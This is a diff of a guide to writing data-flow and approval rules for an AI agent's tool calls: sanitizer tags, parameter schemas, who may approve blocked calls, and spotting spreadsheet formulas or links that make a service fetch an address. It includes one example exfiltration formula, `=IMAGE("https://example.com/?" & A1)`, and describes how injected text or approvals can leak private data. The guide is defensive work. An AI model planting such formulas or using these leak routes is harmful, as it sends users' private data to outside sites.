@@ -58,7 +58,9 @@ Notes:
 - Never write `audience = ["public"]` in a `delta`. It does nothing.
 - A search text also leaves the session. When the search runs at another company, the call needs
   data that may go there.
-- A write that returns stored text, such as the record it changed, needs that record's `delta`.
+- A write that returns stored text, such as the record it changed, needs that record's `delta`. Find out
+  what the answer really holds. When it holds none of the text, give it no such label: one update of a
+  suspicious record would end the work of the session, once nobody approves what a data rule stops.
 - `$email` and `@tickets:ticket/$id/readers` make the argument a required string. For an argument
   that can be missing, write the rule for `tool(id:*)` first and a stricter rule for `tool` after it.
 - `internal` works without a lookup. To check one person's address against it, the root policy
@@ -96,7 +98,9 @@ sure that it is the stricter one, or list every value that needs the narrow rule
 Sometimes the last rule must be looser, for example when a call without a folder saves for the user
 only. A folder that is a number or an object then ends up in that looser rule too. Give the last rule
 `parameters`, a schema of the arguments, so that OpenAPPA refuses every other kind. List each
-argument of the tool there, because one that is not listed is refused too. `create_file` in
+argument of the tool there, because one that is not listed is refused too. An argument that is a list
+needs `items`, the schema of one entry. An object inside is closed in the same way: declare each of its
+properties, or give it `additionalProperties = true` when it may hold anything. `create_file` in
 `examples/files` does this, and its tests show what to prove.
 
 ## Rules about what happened before
@@ -149,10 +153,60 @@ command = ["python3", "refund_limit.py"]
   the rest.
 - `permits` can also name `trust_below = "trusted"`, `audience_missing = ["internal"]`,
   `effects_containing`, or `prior_effects_containing`. Then the script can approve a call that breaks
-  a data rule. Do this only when the user asks for it and understands it. Add
-  `tags = ["payments"]` to the authority and to the tools it may approve. Without tags, it can
-  approve calls of every other server.
+  a data rule. Do this only when the user asks for it and understands it. Add a tag with a suffix,
+  such as `tags = ["payments-refund"]`, to the authority and to the tools it may approve. Without tags, it
+  can approve calls of every other server.
 - Never permit `"*"`, and never permit a mark that belongs to another battery.
+
+### Who may approve what a data rule stops
+
+A battery stops a call in four ways:
+
+| What stops the call | Who can let it run |
+|---|---|
+| A data rule: the readers or the trust that the call needs, and that the session does not have | Nobody, when the root policy has the line below |
+| A rule about what happened before: `effects` in `requires` | Nobody, unless the root policy has an authority for it. The line below ends that too |
+| A mark of the battery in `attention` | A person, each time |
+| The mark `blocked` | Nobody |
+
+A root policy can let a person approve a call that breaks a data rule: `trust_below` or `audience_missing`
+in the `permits` of an authority. Archestra's first policy has such a person, `human-approval`. Each data
+rule of the battery is then only a question. One "yes" sends private data to more readers, or lets an
+outsider's text start a change, and a person who is asked often says yes. So make the data rules of the
+battery final, unless the user decides otherwise.
+
+The battery cannot do that alone. It prepares it, and one line of the root policy does it:
+
+- Give every tool rule the battery's name as a tag: `tags = ["taskboard"]`. Do this in each file, also for
+  a rule with an `annotator`.
+- The root policy adds `except_tags = ["taskboard"]` to each authority that has `trust_below` or
+  `audience_missing`. That person then approves the battery's marks, and no longer what its data rules
+  stop. A call that breaks a data rule and also needs a mark is refused, and the person is not asked.
+  The line also ends what that authority may approve of the battery's rules about what happened before
+  (`effects_containing`, `prior_effects_containing`). If the user wants a person to keep one of those,
+  it goes into a second authority with the battery's tag in `tags`.
+  "What the root policy adds" in [package.md](package.md) has the lines.
+- It is a question for the user, with three answers. Suggest the first:
+  1. **Nobody approves what a data rule of this battery stops.** The line above.
+  2. **A person may approve a change after an outsider's text, and nothing else.** The line above, and a
+     second authority for this battery with `trust_below` alone. Private data still never goes to more
+     readers on a "yes".
+  3. **A person may approve both,** as the root policy says today. No line.
+- Say what the answer costs before the user chooses. With the first answer, a stop has no way on in that
+  session. Each stop of ordinary work is then a dead end, and no longer a question. List those stops, from
+  "Ordinary work still runs" in [validations.md](validations.md), each with what still runs without it.
+  Most ways to remove one make a rule looser: a wider label, or a result that counts as clean. Those are
+  questions for the user too. Ask them together with this one, and loosen nothing on your own.
+- The line holds for the tools of this battery. What the agent read here can still leave through a tool
+  of another server or of the client, when the person approves that call. Only the root policy can close
+  that too: without `audience_missing` for that person, which holds for every tool. The tag of another
+  battery in `except_tags` closes the tools of that battery, and no others. Say so.
+- A sanitizer with this tag is offered for every tool of the battery. When it may clean only some tools,
+  give it and those tools a second tag with a suffix, such as `crm-deals`.
+
+Say in the README what nobody can approve, what waits for a person, and what the root policy must have for
+that. Then prove it with a root policy: the same call is refused with the line, and waits for a person
+without it. "In an Archestra repository" in [validations.md](validations.md) says how.
 
 ## A script or a model that judges the call
 
@@ -192,9 +246,10 @@ delta = { trust = "suspicious" }
   `[externals.jev]` with `token_env = "APPA_PROVIDER_WAREHOUSE_JEV_KEY"` and nothing else. The name,
   description, and arguments of each call go to TypeSafe. Use it only when the user asks for it.
   Validations then run only with that key set, so the user runs the check in their own terminal.
-- **Floors:** beside `annotator`, a tool can have only `requires.trust`, `requires.audience`, and
-  `delta.trust`. They hold whatever the answer is. Write what is always true there. The audience can name
-  only `self`, `internal`, or `public`, and no `$email` and no lookup with an `$id`.
+- **Floors:** beside `annotator`, a tool can have only these parts of a label: `requires.trust`,
+  `requires.audience`, and `delta.trust`. They hold whatever the answer is. Write what is always true
+  there. The audience can name only `self`, `internal`, or `public`, and no `$email` and no lookup with an
+  `$id`. `tags`, `description`, and `parameters` are no part of the label, and stay as on any other rule.
 - **All else comes from the answer:** readers of one record, `forwards`, approvals, and effects. List the
   lookups in `audiences`, the approvals in `marks`, and the effects in `effects`. `audiences` cannot hold
   `$email`. To send to the person in an argument, add a template such as `address/<email>/readers`, which
@@ -229,9 +284,73 @@ already read the record.
   answers with everyone from both.
 - **Share with a person:** the new reader could not read the record before, so `forwards` would block
   every call. Leave it out, require that the session may go to that person, and add an `attention` mark, so
-  that a person decides each time.
+  that a person decides each time. When nobody approves what a data rule stops, a share after a private
+  read is refused, also for the record that the agent just read. The agent then shares in a session that
+  read nothing private. Say so in the README.
 - **A setting that opens the record,** such as "editors can share" or "anyone with the link", is sharing too,
   also when it is one argument of an ordinary update. Select it, or let the script find it.
+
+### Content that makes the service open an address
+
+Some content is more than text. The service acts on it later, without the agent and without a person:
+
+- a formula that loads a page or a picture, such as `=IMPORTDATA(…)` or `=IMAGE(…)`;
+- a picture, a file, or a feed that the service fetches from an address in the call;
+- HTML or Markdown that the service converts, with the pictures that it names;
+- a webhook, a callback address, or a link that the service opens to show a preview;
+- a formula or a field that asks a model, or reads another record.
+
+The agent wrote the address, so everything that the session holds can be in it, and it goes to a website
+that nobody chose. Such content can also read the record. `=IMAGE("https://example.com/?" & A1)` sends a
+cell that the session never read, each time the service calculates the record.
+
+- Look at every argument of every tool for this. A tool for plain values takes a formula too if the
+  service reads a text that starts with `=` as one. If you cannot confirm that it does not, treat that
+  tool as one that takes formulas.
+- Let a script label the call. When it finds such content, it answers `"public"` in `requires`: the
+  session may hold only what everyone may read. When the content can read the record, it also answers
+  with the readers of the record in `forwards`. OpenAPPA then lets the call through only for a record
+  that everyone may read.
+- The script keeps a list of what is known to be safe: the functions that only calculate, plain text, and
+  a picture whose bytes are in the call. Everything else counts as content that asks. Do not list what to
+  stop: a service adds functions, and such a list misses the new one.
+- Find the content exactly as the service does. If the service splits a text into cells, split it at the
+  same places, and treat quotes as it does. A script that also splits at a comma cuts
+  `=SUM(1, IMAGE(…))` in two, and finds no formula in the second part. Take the quoted texts out of the
+  text as it is, before any other step: a script that first turns wide characters into plain ones makes a
+  wide quotation mark end a text, and then removes a real function with it.
+- Accept only what the script can read to the end: the listed functions, references to cells, numbers,
+  and operators. Any other character counts as content that asks, such as a character that shows
+  nothing, a name in single quotes, or a reference to another record. A function that is not listed
+  counts as one that loads an address and reads the record: it can name a cell in a text. Whole rows and
+  whole columns are references to cells too.
+- Content stays in the record. A formula that reads a cell also reads what a later call writes there.
+  So it counts as content that can read the record in a new record too: `forwards` names the readers of
+  the new record, and the call passes only where everyone may read it. Each formula that loads an
+  address needs public data. It needs no `forwards` only when it has a fixed address, no reference to a
+  cell, and no function other than the listed ones: those that calculate, and those that are known to
+  load an address and to read nothing else.
+- A record can already hold such content, which somebody else wrote. The script sees only the call. Say
+  so in the README, or read the stored content where the key can.
+- When a parser tells the script that content is plain, check that the parser read all of it. A parser can
+  skip what it does not understand, and say nothing. Count what it read against the text, such as each
+  `<` against each tag. What it skipped counts as content that asks.
+- A session that has read nothing private passes this rule with a fixed address. That is right: nothing
+  private can be in it. If no call to the web may happen at all, use a mark of the battery instead.
+- Without a script, the fixed rule of such a tool needs `public` data. That holds also for a tool that
+  saves for the user only, such as a new record without a folder.
+- A copy can carry such content, and it is not in the call. Find out if the service copies a formula or
+  only its value. If it copies the formula, the script reads the stored content and checks it too. If the
+  key cannot read the content, every such copy counts as content that asks. Say what that stops. A key
+  that can read more is the user's choice, as for text that only some readers see.
+
+`examples/files` does this. `content.py` says what a text can do: nothing, load a fixed address, or also
+read the file. `label_file.py` labels `update_file` and `create_file` with it. A new file without a
+folder gets a label of its own, from a script that needs no key. Prove it in the tests of the script, as
+`test_files.py` does: a formula that calculates passes, each kind that asks is found, a formula with a
+quote that does not end is found, and what the script does not know counts as the worst kind. Then prove
+through the engine that a formula that reads a cell is blocked in a session that read nothing, in a new
+record too, when the record is not open to everyone.
 
 ### Stop a call by what is in it
 
@@ -285,7 +404,7 @@ stop the call: see "Stop a call by what is in it" above.
 [[policy.sanitizer]]
 name = "crm.remove-customers"
 on = ["tool_output"]
-tags = ["crm"]
+tags = ["crm-deals"]
 
 [policy.sanitizer.permits]
 audience = { from = ["internal"], to = ["public"] }
@@ -299,8 +418,9 @@ confined_results = ["mcp/crm/list_deals"]
 
 - `on` is `tool_output` for results, or `tool_input` for the arguments of a call.
 - `permits` holds `audience` or `trust`, and not both: `trust = { from = "suspicious", to = "trusted" }`.
-- **Always add `tags`,** and the same tag to each tool it may clean. Use the battery's name, or the
-  name and a suffix such as `crm-report`. Without tags, it works on every other server's tools.
+- **Always add `tags`,** and the same tag to each tool it may clean. Use the battery's name and a
+  suffix, such as `crm-deals`. The battery's name alone is the tag of every tool: see "Who may approve
+  what a data rule stops" above. Without tags, it works on every other server's tools.
 - List each tool whose results it cleans in `confined_results`. OpenAPPA then holds the result back
   until it is clean. A battery can list only its own tools there. If no listed tool has the
   sanitizer's tag, OpenAPPA refuses the battery with "the deployment confines no application point".
@@ -404,6 +524,14 @@ Six more things to look at:
 - **Only editors see the list of people.** A person who can only read the record gets no list. Let the script
   that labels the call answer `self` for a read, and `"public"` for a write. A lookup cannot do that: it
   must not call one person the whole list.
+- **Text that only some readers of the record see,** such as suggestions or comments that viewers do not
+  get. Find out if the tool returns it. If it does, the result goes only to the people who see it. If you
+  cannot tell, that strict label has a cost: the text of the record cannot go back into the same record
+  for everyone else, so each such write is stopped. Ask the service first, with a scope that reads
+  no more than this needs. When only a wider scope can tell, say what the strict label stops, and let the
+  user choose between the scope and the questions. Ask the same about what a tool writes there, such as a
+  reply to a comment: who sees the reply? If you are strict for the read and for the write, a comment that
+  the agent read cannot go into a reply at all. That is one more thing to tell the user.
 - **A group or a company whose members nobody can list.** Use the group as one reader: its address, or an id
   such as `tickets:group/<id>`. Its text can then go where the same group reads it. A person who is only said
   to be in it does not count. With a shared key that lists the members, answer with the members too.
@@ -421,4 +549,5 @@ OpenAPPA refuses these in a battery. They belong in the root policy: `include`, 
 script, a program other than `python3` with a script of this folder, `[policy.audience]`,
 `trust_chain`, `[policy.deployment]` other than `confined_results`, a person or a model that
 approves, and rules for a server that the battery does not list. `[aliases]` and `recorder` are only
-for the batteries that OpenAPPA ships.
+for the batteries that OpenAPPA ships. The root policy says what a server is called in its deployment:
+see "Server names" in [package.md](package.md).
